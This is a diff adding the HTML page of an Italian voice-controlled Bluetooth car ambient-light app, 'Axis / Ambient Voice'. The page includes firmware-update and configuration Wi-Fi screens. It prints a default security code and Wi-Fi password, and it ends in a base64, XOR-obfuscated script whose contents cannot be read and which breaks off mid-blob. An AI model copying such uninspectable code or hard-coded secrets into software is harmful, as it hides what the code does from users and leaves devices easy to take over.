@@ -1,0 +1,296 @@
+<!DOCTYPE html>
+<html lang="it"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#02060c">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<meta name="apple-mobile-web-app-title" content="Ambient">
+<link rel="apple-touch-icon" href="./icon-180.png">
+<link rel="icon" type="image/png" href="./icon-192.png">
+<link rel="manifest" href="./manifest.json">
+<title>Axis</title>
+<style>
+:root{--m:#ff3df0;--v:#8b5cf6;--a:#ffb020;--g:#22e39b;--r:#ff4d6d;--amb:#a855f7;--grad:linear-gradient(90deg,#00e5ff,#8b5cf6,#ff3df0);--c:#00e5ff;--c2:#4df3ff;--cd:#00e5ff33;--cl:#00e5ff1a;--bg:#02060c;--txt:#d8faff;--mut:#5f9aa8;--warn:#ffb020;--ko:#ff4060;--glow:0 0 12px #00e5ff88;--lvl:0}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;background:var(--bg);color:var(--txt);font:14px/1.45 "SF Mono",ui-monospace,Menlo,Consolas,"Roboto Mono",monospace}
+body{min-height:100vh;padding-bottom:96px;overflow-x:hidden;
+ background:radial-gradient(700px 420px at 50% 8%,color-mix(in srgb,var(--amb) 22%,transparent),transparent 70%),radial-gradient(600px 500px at 110% 40%,#ff3df014,transparent 70%),radial-gradient(600px 500px at -10% 80%,#8b5cf61c,transparent 70%),
+ linear-gradient(#00e5ff08 1px,transparent 1px) 0 0/100% 4px,var(--bg)}
+body:before{content:"";position:fixed;inset:0;pointer-events:none;z-index:0;
+ background-image:linear-gradient(var(--cl) 1px,transparent 1px),linear-gradient(90deg,var(--cl) 1px,transparent 1px);background-size:36px 36px;
+ mask-image:radial-gradient(circle at 50% 30%,#000 10%,transparent 75%);-webkit-mask-image:radial-gradient(circle at 50% 30%,#000 10%,transparent 75%)}
+main{position:relative;z-index:1;max-width:560px;margin:auto;padding:max(16px,env(safe-area-inset-top)) 14px 0}
+.top{display:flex;justify-content:space-between;font-size:11px;letter-spacing:.2em;color:var(--mut);text-transform:uppercase}
+.top b:last-child{color:var(--g)}.top b{color:var(--c);font-weight:600;text-shadow:var(--glow)}
+h1{font-size:13px;letter-spacing:.45em;text-transform:uppercase;background:var(--grad);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;font-weight:600;margin:18px 0 4px}
+.sub{color:var(--mut);font-size:12px;letter-spacing:.08em;margin-bottom:16px}
+/* ---------- pannelli con angoli ---------- */
+.p{position:relative;background:linear-gradient(180deg,#00e5ff0d,#00e5ff04);border:1px solid var(--cd);padding:16px;margin-bottom:14px;
+ clip-path:polygon(0 0,calc(100% - 14px) 0,100% 14px,100% 100%,14px 100%,0 calc(100% - 14px))}
+.p:before,.p:after{content:"";position:absolute;width:14px;height:14px;border:2px solid var(--pc,var(--c));filter:drop-shadow(0 0 8px var(--pc,var(--c)))}
+.p:after{border-color:var(--pc2,var(--m));filter:drop-shadow(0 0 8px var(--pc2,var(--m)))}
+.p:before{top:-1px;left:-1px;border-right:0;border-bottom:0}.p:after{bottom:-1px;right:-1px;border-left:0;border-top:0}
+.lbl{font-size:10px;letter-spacing:.3em;text-transform:uppercase;color:var(--c);background:var(--grad);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;margin:0 0 12px;display:flex;align-items:center;gap:8px}
+.lbl:after{content:"";flex:1;height:1px;background:linear-gradient(90deg,#ff3df066,transparent)}
+/* ---------- nucleo ---------- */
+.core{position:relative;width:250px;height:250px;margin:6px auto 4px}
+.core svg{position:absolute;inset:0;width:100%;height:100%;overflow:visible}
+.r1{animation:spin 18s linear infinite}.r2{animation:spin 11s linear infinite reverse}.r3{animation:spin 26s linear infinite}.r4{animation:spin 7s linear infinite reverse}
+.core svg g{transform-origin:125px 125px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.listen .r2{animation-duration:2.5s}.listen .r4{animation-duration:1.5s}
+.heart{position:absolute;left:50%;top:50%;width:96px;height:96px;border-radius:50%;transform:translate(-50%,-50%) scale(calc(1 + var(--lvl)*.0035));
+ background:radial-gradient(circle,#ffffff 0%,var(--amb) 30%,color-mix(in srgb,var(--amb) 40%,transparent) 55%,transparent 72%);box-shadow:0 0 calc(30px + var(--lvl)*.6px) var(--amb),0 0 80px color-mix(in srgb,var(--amb) 50%,transparent);transition:transform .12s,box-shadow .4s,background .6s;
+ display:grid;place-items:center}
+.heart span{font-size:11px;letter-spacing:.25em;color:#fff;text-shadow:0 0 6px #000,0 0 2px #000;font-weight:800;text-transform:uppercase}
+.status{text-align:center;font-size:11px;letter-spacing:.35em;text-transform:uppercase;color:var(--c);text-shadow:var(--glow);min-height:16px}
+.say{text-align:center;color:var(--mut);font-size:12px;margin:4px 0 14px}
+.say b{color:var(--txt)}
+/* ---------- luci ---------- */
+.lights{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px;margin-bottom:14px}
+.lt{cursor:pointer;margin:0;transition:transform .15s}.lt:active{transform:scale(.97)}
+.lt{border-color:color-mix(in srgb,var(--pc) 35%,transparent);background:linear-gradient(160deg,color-mix(in srgb,var(--pc) 18%,transparent),transparent 70%)}
+.lt.sel{background:linear-gradient(160deg,color-mix(in srgb,var(--pc) 35%,transparent),transparent);border-color:var(--pc)}
+.ring{width:54px;height:54px;border-radius:50%;border:3px solid;margin-bottom:10px;position:relative;transition:.4s}
+.ring:after{content:"";position:absolute;inset:7px;border-radius:50%;background:currentColor;opacity:.85;filter:blur(1px)}
+.lt b{display:block;letter-spacing:.2em;text-transform:uppercase;font-size:13px}
+.lt small{color:var(--mut);font-size:11px;letter-spacing:.1em}
+.dot{display:inline-block;width:6px;height:6px;background:var(--ko);margin-right:6px;vertical-align:middle;box-shadow:0 0 6px var(--ko)}
+.dot.on{background:var(--c);box-shadow:var(--glow)}
+/* ---------- selettore e palette ---------- */
+.seg{display:flex;border:1px solid var(--cd);margin-bottom:16px}
+.seg button{flex:1;background:none;border:0;border-right:1px solid var(--cd);color:var(--mut);padding:10px 4px;font:inherit;font-size:11px;letter-spacing:.2em;text-transform:uppercase}
+.seg button:last-child{border-right:0}
+.seg button.a{background:linear-gradient(90deg,#00e5ff33,#8b5cf644,#ff3df033);color:#fff;text-shadow:0 0 8px #ff3df0}
+.pal{display:grid;grid-template-columns:repeat(6,1fr);gap:10px 6px;justify-items:center}
+.hx{width:46px;height:52px;border:0;cursor:pointer;clip-path:polygon(50% 0,100% 25%,100% 75%,50% 100%,0 75%,0 25%);transition:transform .12s,filter .12s;filter:drop-shadow(0 0 6px currentColor)}
+.hx:active{transform:scale(.85);filter:brightness(1.4)}
+.pal span{display:block;font-size:9px;letter-spacing:.08em;text-transform:uppercase;color:var(--mut);text-align:center;margin-top:4px}
+.acts{display:grid;grid-template-columns:repeat(4,1fr);gap:8px;margin-top:16px}
+/* ---------- bottoni e campi ---------- */
+.btn{background:var(--cl);border:1px solid var(--c);color:var(--c);font:inherit;font-size:11px;letter-spacing:.2em;text-transform:uppercase;padding:11px 10px;cursor:pointer;text-shadow:var(--glow);
+ clip-path:polygon(8px 0,100% 0,100% calc(100% - 8px),calc(100% - 8px) 100%,0 100%,0 8px)}
+.btn:active{background:var(--cd)}
+.btn.f{background:linear-gradient(90deg,#00e5ff,#8b5cf6 55%,#ff3df0);border:0;color:#fff;text-shadow:0 0 4px #0006;font-weight:700}
+.btn.g{border-color:var(--cd);color:var(--txt);text-shadow:none}
+.btn.s{padding:8px 10px}
+.btn i{display:block;font-style:normal;font-size:18px;margin-bottom:4px}
+.k1{border-color:#8b5cf6;color:#b9a3ff}.k1 i{color:#8b5cf6;text-shadow:0 0 10px #8b5cf6}
+.k2{border-color:var(--a);color:#ffd27a}.k2 i{color:var(--a);text-shadow:0 0 10px var(--a)}
+.k3{border-color:var(--g);color:#8af5c9}.k3 i{color:var(--g);text-shadow:0 0 10px var(--g)}
+.k4{border-color:var(--r);color:#ff9aac}.k4 i{color:var(--r);text-shadow:0 0 10px var(--r)}
+.acts .btn{text-shadow:none;background:#ffffff06}
+.row{display:flex;gap:8px;align-items:center}.grow{flex:1}
+input,select{width:100%;padding:12px;background:#00101688;border:1px solid var(--cd);color:var(--txt);font:inherit;outline:none;border-radius:0}
+input:focus,select:focus{border-color:var(--c);box-shadow:var(--glow)}
+input[type=range]{padding:0;accent-color:var(--c)}
+label{display:block;font-size:10px;letter-spacing:.25em;text-transform:uppercase;color:var(--mut);margin:14px 0 6px}
+.big{font-size:24px;text-align:center;letter-spacing:.35em;text-transform:uppercase;color:var(--c);text-shadow:var(--glow)}
+.hint{font-size:12px;color:var(--mut);margin-top:8px}
+.term{font-size:12px;color:var(--c);margin-top:10px;min-height:18px;white-space:pre-wrap}
+.term:before{content:"> ";color:var(--mut)}
+.term.ko{color:var(--warn)}
+.term.ok{color:var(--g);text-shadow:0 0 8px #22e39b66}
+details summary{color:var(--mut);cursor:pointer;margin-top:14px;font-size:11px;letter-spacing:.2em;text-transform:uppercase}
+.devhead{display:flex;justify-content:space-between;align-items:center;margin-bottom:8px}
+.devhead b{letter-spacing:.25em;text-transform:uppercase}
+.btns{display:flex;flex-wrap:wrap;gap:8px;margin-top:12px}
+.sw2{display:flex;justify-content:space-between;align-items:center;gap:12px;margin-top:14px}
+.tg{width:48px;height:24px;border:1px solid var(--cd);background:none;position:relative;flex:none}
+.tg:after{content:"";position:absolute;top:3px;left:3px;width:16px;height:16px;background:var(--mut);transition:.2s}
+.tg.a{border-color:var(--c)}.tg.a:after{left:27px;background:var(--c);box-shadow:var(--glow)}
+/* ---------- navigazione ---------- */
+nav{position:fixed;left:0;right:0;bottom:0;z-index:5;display:flex;justify-content:center;padding:8px 14px max(10px,env(safe-area-inset-bottom));
+ background:linear-gradient(0deg,var(--bg) 60%,transparent);}
+nav div{display:flex;max-width:560px;width:100%;border:1px solid var(--cd);background:#02060ce6;backdrop-filter:blur(10px)}
+nav button{flex:1;background:none;border:0;color:var(--mut);font:inherit;font-size:10px;letter-spacing:.25em;text-transform:uppercase;padding:12px 4px;position:relative}
+nav button.a{color:var(--c);text-shadow:var(--glow)}
+nav button.a:before{content:"";position:absolute;left:20%;right:20%;top:-1px;height:2px;background:var(--grad);box-shadow:0 0 10px #ff3df0}
+nav button:nth-child(2).a{color:#c4b0ff;text-shadow:0 0 10px #8b5cf6}nav button:nth-child(3).a{color:#ff9cf5;text-shadow:0 0 10px #ff3df0}
+.page{display:none}.page.a{display:block;animation:fade .35s}
+@keyframes fade{from{opacity:0;filter:blur(4px)}}
+/* ---------- modale, toast, avvio ---------- */
+.modal{position:fixed;inset:0;background:#000c;display:none;align-items:flex-end;justify-content:center;z-index:9}
+.modal.a{display:flex}
+.sheet{width:100%;max-width:560px;max-height:75vh;overflow:auto;margin:0;background:#020b12}
+.dev{display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--cd)}
+.dev small{color:var(--mut);display:block;font-size:11px}
+.tag{font-size:9px;padding:1px 6px;border:1px solid var(--c);color:var(--c);margin-left:6px;letter-spacing:.15em}
+.toast{position:fixed;left:50%;bottom:104px;transform:translateX(-50%);background:#021018;border:1px solid var(--c);color:var(--c);padding:9px 16px;font-size:12px;letter-spacing:.1em;
+ opacity:0;transition:.25s;z-index:10;pointer-events:none;box-shadow:var(--glow);white-space:nowrap}
+.toast.a{opacity:1}
+#boot{position:fixed;inset:0;background:var(--bg);z-index:20;display:flex;flex-direction:column;justify-content:center;padding:30px;font-size:12px;color:var(--c);letter-spacing:.12em;transition:opacity .6s}
+#boot div{opacity:0;animation:in .2s forwards}
+#boot .ok{color:var(--txt)}
+@keyframes in{to{opacity:1}}
+.scan{position:fixed;left:0;right:0;height:120px;top:-120px;background:linear-gradient(180deg,transparent,#00e5ff0d,transparent);animation:sweep 6s linear infinite;pointer-events:none;z-index:2}
+@keyframes sweep{to{top:110%}}
+
+/* ================= AXIS · restyle (by MARTINVOLT) ================= */
+:root{--c:#a5dcff;--c2:#d6f0ff;--cd:#ffffff1c;--cl:#ffffff0d;--glow:none;--bg:#06070d;--txt:#eef1ff;--mut:#8b90ab;--grad:linear-gradient(90deg,#7cf0ff,#a78bfa,#ff7ad9)}
+html,body{font:15px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Inter,system-ui,sans-serif}
+body{background:radial-gradient(560px 460px at 50% 4%,color-mix(in srgb,var(--amb) 30%,transparent),transparent 70%),radial-gradient(500px 400px at 100% 90%,#a78bfa14,transparent 70%),#06070d}
+body:before,.scan{display:none}
+.top{font-size:11px;letter-spacing:.18em}
+.top b{text-shadow:none;color:#fff}
+.p{clip-path:none;border-radius:22px;background:#ffffff0b;border:1px solid #ffffff17;-webkit-backdrop-filter:blur(14px);backdrop-filter:blur(14px)}
+.p:before,.p:after{display:none}
+.lbl{letter-spacing:.22em;font-size:10px;color:var(--mut);background:none;-webkit-text-fill-color:var(--mut)}
+.lbl:after{background:#ffffff14}
+.core{width:290px;height:290px;margin:10px auto 0}
+.core:before,.core:after{content:"";position:absolute;left:50%;top:50%;width:190px;height:190px;margin:-95px 0 0 -95px;border-radius:50%;border:1.5px solid var(--amb);opacity:0}
+.core.listen:before{animation:rip 2.4s ease-out infinite}.core.listen:after{animation:rip 2.4s ease-out 1.2s infinite}
+@keyframes rip{0%{transform:scale(.9);opacity:.55}100%{transform:scale(1.55);opacity:0}}
+.heart{width:190px;height:190px;background:none;box-shadow:0 0 calc(50px + var(--lvl)*.8px) color-mix(in srgb,var(--amb) 55%,transparent);animation:breathe 4.5s ease-in-out infinite}
+.core.listen .heart{animation-duration:1.6s}
+@keyframes breathe{50%{filter:brightness(1.18)}}
+.heart:before{content:"";position:absolute;inset:0;border-radius:50%;background:conic-gradient(from 0deg,var(--amb),#7cf0ff,#a78bfa,#ff7ad9,var(--amb));animation:spin 9s linear infinite}
+.core.listen .heart:before{animation-duration:2.4s}
+.heart:after{content:"";position:absolute;inset:9px;border-radius:50%;background:radial-gradient(circle at 50% 35%,#1b1f33,#07080f 75%);box-shadow:inset 0 0 30px #000}
+.heart span{position:relative;z-index:1;font-size:21px;font-weight:300;letter-spacing:.34em;margin-right:-.34em;color:#fff;text-shadow:0 0 14px var(--amb)}
+.status{font-size:11px;letter-spacing:.28em;color:var(--c);text-shadow:none;margin-top:6px}
+.wave{display:flex;justify-content:center;align-items:center;gap:4px;height:34px;margin:12px 0 2px}
+.wave i{width:4px;height:5px;border-radius:3px;background:linear-gradient(#7cf0ff,#a78bfa,#ff7ad9);opacity:.55;transition:height .2s}
+#core.listen+.wave i{opacity:1;animation:eq .9s ease-in-out infinite}
+@keyframes eq{0%,100%{height:5px}50%{height:30px}}
+.wave i:nth-child(2n){animation-delay:-.15s!important}.wave i:nth-child(3n){animation-delay:-.4s!important}.wave i:nth-child(5n){animation-delay:-.65s!important}.wave i:nth-child(7n){animation-delay:-.3s!important}
+.lt{border-radius:22px}
+.ring{border-width:2px}
+.dot{border-radius:50%}
+.seg{border:0;background:#ffffff0d;border-radius:14px;padding:3px;gap:2px}
+.seg button{border:0;border-radius:11px;letter-spacing:.12em}
+.seg button.a{background:#ffffff1f;color:#fff;text-shadow:none}
+.hx{clip-path:none;border-radius:50%;width:42px;height:42px;filter:none;box-shadow:0 4px 14px currentColor;opacity:.95}
+.btn{clip-path:none;border-radius:14px;border:1px solid #ffffff22;background:#ffffff0d;color:var(--txt);text-shadow:none;letter-spacing:.12em}
+.btn.f{background:linear-gradient(90deg,#7cf0ff,#a78bfa 55%,#ff7ad9);color:#0a0b14;border:0;font-weight:700;text-shadow:none}
+.btn.g{color:var(--mut)}
+.acts .btn{background:#ffffff0a}
+.k1,.k2,.k3,.k4{border-color:#ffffff1c}
+input,select{border-radius:12px;background:#ffffff0d;border:1px solid #ffffff1c;font-family:inherit}
+input:focus,select:focus{border-color:var(--c);box-shadow:none}
+.big{letter-spacing:.3em;text-shadow:none;color:#fff}
+.term{font-family:ui-monospace,Menlo,Consolas,monospace;color:var(--c)}
+.tg{border-radius:14px;border-color:#ffffff2a}.tg:after{border-radius:50%}.tg.a{background:#a78bfa55;border-color:#a78bfa}.tg.a:after{box-shadow:none;background:#fff}
+nav{background:linear-gradient(0deg,#06070d 55%,transparent)}
+nav div{border-radius:20px;border:1px solid #ffffff1a;background:#0d0f1ccc}
+nav button{letter-spacing:.14em;font-size:11px}
+nav button.a{color:#fff;text-shadow:none}nav button.a:before{border-radius:2px;left:30%;right:30%;box-shadow:none}
+nav button:nth-child(2).a,nav button:nth-child(3).a{color:#fff;text-shadow:none}
+.toast{border-radius:14px;box-shadow:none;background:#12142a;border-color:#ffffff22;color:#fff}
+.sheet{border-radius:22px 22px 0 0;background:#0b0d1a}
+.tag{border-radius:6px}
+#boot{font-family:ui-monospace,Menlo,monospace}
+
+.btov{position:fixed;inset:0;z-index:30;background:radial-gradient(500px 420px at 50% 20%,#a78bfa33,transparent 70%),#06070d;display:none;flex-direction:column;align-items:center;justify-content:center;padding:30px;text-align:center}
+.btov.a{display:flex}.btov img{width:120px;height:120px;border-radius:28px;margin-bottom:22px;box-shadow:0 0 50px #a78bfa66}
+.btov h2{margin:0 0 6px;font-weight:300;letter-spacing:.3em;font-size:20px}.btov p{color:var(--mut);margin:0 0 22px;max-width:320px}.btov input{max-width:300px;text-align:center;margin-bottom:14px}
+</style></head><body>
+<div class="btov" id="btov"><img src="./icon-192.png" alt=""><h2>AMBIENT VOICE</h2><p>Accendi il Bluetooth, avvicinati alla scheda e tocca Collega.</p>
+ <input id="btpin" type="password" placeholder="Codice di sicurezza" autocomplete="off"><button class="btn f" style="width:100%;max-width:300px" onclick="btConnect()">Collega</button><div class="hint" id="btmsg" style="max-width:300px"></div></div>
+<div class="scan"></div>
+<div id="boot"></div>
+<main>
+ <div class="top"><span><b id="brand">AXIS</b> · voice</span><span id="clock">--:--</span><span>BLE <b id="blec">0/0</b></span></div>
+
+<!-- ============ LUCI ============ -->
+<section class="page a" id="p0">
+ <div class="core" id="core"><div class="heart"><span id="cname">AXIS</span></div></div>
+ <div class="wave" id="wave"><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i><i></i></div>
+ <div class="status" id="micst">TOCCA IL CERCHIO E PARLA</div>
+ <div style="text-align:center;font-size:9px;letter-spacing:.5em;color:var(--mut);margin-top:-2px;opacity:.7">BY MARTINVOLT</div>
+ <div class="say" id="say"></div>
+
+ <div class="lights" id="lights"></div>
+
+ <div class="p">
+  <div class="lbl">Matrice colore</div>
+  <div class="seg" id="seg"></div>
+  <div class="pal" id="pal"></div>
+  <div class="acts">
+   <button class="btn k1" onclick="act('piu scuro')"><i>◐</i>Scuro</button>
+   <button class="btn k2" onclick="act('piu chiaro')"><i>◑</i>Chiaro</button>
+   <button class="btn k3" onclick="act('accendi')"><i>◉</i>On</button>
+   <button class="btn k4" onclick="act('spegni')"><i>○</i>Off</button>
+  </div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Console comandi</div>
+  <div class="row"><input class="grow" id="cmd" placeholder="Axis, metti la striscia viola"><button class="btn f" onclick="sendCmd()">Esegui</button></div>
+  <div class="term" id="log">Sistema pronto.</div>
+ </div>
+</section>
+
+<!-- ============ DISPOSITIVI ============ -->
+<section class="page" id="p1">
+ <h1>// Dispositivi</h1><div class="sub">Centraline controllate al posto del telefono</div>
+ <div id="devs"></div>
+</section>
+
+<!-- ============ IMPOSTAZIONI ============ -->
+<section class="page" id="p2">
+ <h1>// Impostazioni</h1><div class="sub">Configurazione dell'assistente</div>
+
+ <div class="p">
+  <div class="lbl">Nome dell'assistente</div>
+  <input class="big" id="wake" placeholder="AXIS" autocomplete="off">
+  <div class="hint">Si attiva solo quando sente questo nome. Esempio: «<b id="wex" style="color:var(--c)">Audi</b>, metti viola».</div>
+  <div class="sw2"><div><b>Nome obbligatorio anche nei comandi scritti</b><div class="hint" style="margin:2px 0 0">Per provare come se parlassi</div></div><button class="tg" id="tgw" onclick="this.classList.toggle('a');store()"></button></div>
+  <div class="sw2"><div><b>Risposte vocali</b><div class="hint" style="margin:2px 0 0">Il telefono conferma a voce ogni comando</div></div><button class="tg" id="tgv" onclick="this.classList.toggle('a');store();speak('Risposte vocali attive.')"></button></div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Nomi delle luci</div>
+  <div class="hint" style="margin-top:0">«Metti viola» cambia tutto. Se dici il nome di una luce, cambia solo quella.</div>
+  <div id="names"></div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Passo luminosità</div>
+  <div class="row"><input type="range" id="step" min="5" max="40" class="grow" oninput="$('stv').textContent=this.value+'%'"><b id="stv" style="width:48px;text-align:right;color:var(--c)">15%</b></div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Codice di sicurezza</div>
+  <input id="pin" type="password" placeholder="nuovo codice (minimo 4 caratteri)" autocomplete="off">
+  <div class="hint">Protegge l'aggiornamento del firmware. Codice iniziale: <b>MV2026</b>. Cambialo subito.</div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Wi-Fi di configurazione</div>
+  <div class="hint" style="margin-top:0">Serve solo per aggiornare il firmware. Non accenderlo mentre usi CarPlay o Android Auto: il telefono lascerebbe il Wi-Fi dell'auto.</div>
+  <button class="btn" style="width:100%;margin-top:12px" onclick="wifiOn()">Accendi Wi-Fi di configurazione</button>
+  <div class="hint">Poi collega il telefono alla rete <b>AmbientVoice</b> (password ambient123) e apri <b>192.168.4.1</b>. Si spegne riavviando la scheda.</div>
+ </div>
+
+ <div class="p">
+  <div class="lbl">Aggiornamento firmware</div>
+  <div class="hint" style="margin-top:0">Scegli il file .bin (Arduino IDE → Sketch → Esporta binario compilato).</div>
+  <input type="file" id="fw" accept=".bin">
+  <label>Codice di sicurezza</label><input id="fpin" type="password" autocomplete="off">
+  <button class="btn f" style="width:100%;margin-top:12px" onclick="upd()">Aggiorna</button>
+  <div class="term" id="fwlog"></div>
+ </div>
+
+ <button class="btn f" style="width:100%" onclick="saveSettings()">Salva configurazione</button>
+ <button class="btn g" style="width:100%;margin-top:10px" onclick="resetAll()">Ripristino di fabbrica</button>
+ <div class="hint" style="text-align:center;margin:18px 0;letter-spacing:.15em">WI-FI «AMBIENTVOICE» · AMBIENT.LOCAL · 192.168.4.1</div>
+ <div style="text-align:center;margin:10px 0 4px;font-size:11px;letter-spacing:.4em;background:var(--grad);-webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent">MARTINVOLT</div>
+ <div class="hint" style="text-align:center;margin:0 0 8px;letter-spacing:.2em;font-size:10px">AMBIENT VOICE · © 2026 · tutti i diritti riservati</div>
+</section>
+</main>
+
+<nav><div>
+ <button class="a" onclick="go(0)">Luci</button>
+ <button onclick="go(1)">Dispositivi</button>
+ <button onclick="go(2)">Sistema</button>
+</div></nav>
+
+<div class="modal" id="modal" onclick="if(event.target===this)closeM()"><div class="p sheet">
+ <div class="devhead"><b id="mtitle">Scansione</b><button class="btn g s" onclick="closeM()">Chiudi</button></div>
+ <div id="mlist"></div>
+</div></div>
+<div class="toast" id="toast"></div>
+
+<script>/* Ambient Voice (c) MARTINVOLT - codice protetto */var _K="MARTINVOLT",_D=atob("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